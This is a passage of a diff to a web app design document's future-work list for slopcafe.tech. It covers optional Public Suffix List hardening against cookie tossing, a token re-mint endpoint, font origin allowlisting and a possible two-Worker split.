-refresh the token without a full shell reload. Not needed for v1 of the
-feature.</li>
-<li><strong>Curated font library interaction (<code>font-support-design.md</code>).</strong> If self-hosted
-<code>/fonts/*</code> ships alongside two-domain mode, expose those static font routes on
-<code>slopcafe.tech</code> (or explicitly allowlist their origin in <code>font-src</code>) so
-sandboxed opaque-origin frames can load them.</li>
-<li><strong>Two-Worker split.</strong> Only if code blast-radius isolation on <code>slopcafe.tech</code>
-is later judged worth the duplicated bindings + deploy coordination (§4).</li>
+<li><strong>Public Suffix List (PSL) listing for <code>slopcafe.tech</code>.</strong> Optional post-v1
+hardening to prevent sibling <code>Domain=slopcafe.tech</code> cookie tossing (§11.1);
+not required for v1 due to the ≥2-year registration requirement, scale
+criteria, and slow propagation.</li>
+<li><strong>Token TTL / re-mint UX.</strong> If long-lived open shells with stale iframes
+(or standalone private tabs hitting the ~5 min TTL) prove annoying, a tiny
+same-origin re-mint endpoint (app origin, cookie-gated) could refresh the
+token without a full shell reload. Not needed for v1 of the feature.</li>
+<li><strong>Curated font library interaction (<code>font-support-design.md</code>).</strong> If
+self-hosted <code>/fonts/*</code> ships alongside multi-origin mode, expose those static
+font routes on a dedicated static host (or on content origins) and explicitly
+allowlist that origin in <code>font-src</code>.</li>
+<li><strong>Two-Worker split.</strong> Only if code blast-radius isolation on
+<code>*.slopcafe.tech</code> is later judged worth the duplicated bindings + deploy
+coordination (§4).</li>
 </ul>
